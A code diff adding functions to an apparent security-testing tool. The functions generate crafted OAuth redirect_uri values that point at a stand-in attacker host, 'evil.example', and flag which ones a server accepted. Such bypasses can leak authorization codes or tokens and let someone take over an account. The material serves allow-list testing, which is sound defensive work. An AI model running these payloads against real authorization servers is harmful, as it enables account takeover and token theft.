@@ -312,6 +312,44 @@ def analyze_oauth(url: str) -> dict:
     return {"flow": flow, "issues": issues}
 
 
+def oauth_redirect_variants(legit_redirect: str, attacker: str = "evil.example") -> list[dict]:
+    """Candidate ``redirect_uri`` values to test an OAuth/OIDC allow-list for a bypass. If the authorization server
+    accepts one and sends the code/token there, it's account takeover. Returns ``[{"label","redirect_uri"}, …]``
+    covering the classic allow-list tricks (suffix/subdomain, userinfo ``@``, path append/traversal, encoding,
+    fragment/backslash confusion). ``legit`` is the registered URL; ``attacker`` the host you control. Pure."""
+    rp = urlsplit(legit_redirect or "")
+    scheme = rp.scheme or "https"
+    host = rp.netloc
+    base = f"{scheme}://{host}"
+    out = [
+        ("Full replacement (control)",   f"{scheme}://{attacker}/callback"),
+        ("Attacker as subdomain suffix", f"{scheme}://{host}.{attacker}/callback"),
+        ("Registered host as subdomain", f"{scheme}://{attacker}/{host}"),
+        ("Userinfo @-confusion",         f"{scheme}://{host}@{attacker}/callback"),
+        ("Backslash host confusion",     f"{scheme}://{attacker}\\@{host}/callback"),
+        ("Path append",                  f"{base}.{attacker}/callback"),
+        ("Path traversal escape",        f"{base}/../../@{attacker}/callback"),
+        ("Open-redirect query",          f"{legit_redirect}?redirect={scheme}://{attacker}/"),
+        ("Fragment confusion",           f"{legit_redirect}#@{attacker}/"),
+        ("Encoded slash",                f"{base}%2f{attacker}%2fcallback"),
+        ("Trailing-dot host",            f"{scheme}://{host}./callback"),
+    ]
+    return [{"label": label, "redirect_uri": uri} for label, uri in out]
+
+
+def oauth_redirect_bypasses(legit_redirect: str, accepted: dict, attacker: str = "evil.example") -> list[dict]:
+    """From the variants, the ones the server ACCEPTED that reach the attacker host — the dangerous bypasses.
+    ``accepted`` maps redirect_uri -> bool (did the authorization endpoint accept it, i.e. not reject/error).
+    A variant is a finding when it was accepted AND its effective host/target is the attacker, not the registry."""
+    atk = (attacker or "").lower()
+    hits = []
+    for v in oauth_redirect_variants(legit_redirect, attacker):
+        uri = v["redirect_uri"]
+        if accepted.get(uri) and atk in uri.lower():
+            hits.append(v)
+    return hits
+
+
 # --------------------------------------------------------------------------- SAML analysis
 def analyze_saml(xml: str, *, via_get: bool = False) -> dict:
     """Heuristically inspect a decoded SAML Response/Assertion XML string for common weaknesses.
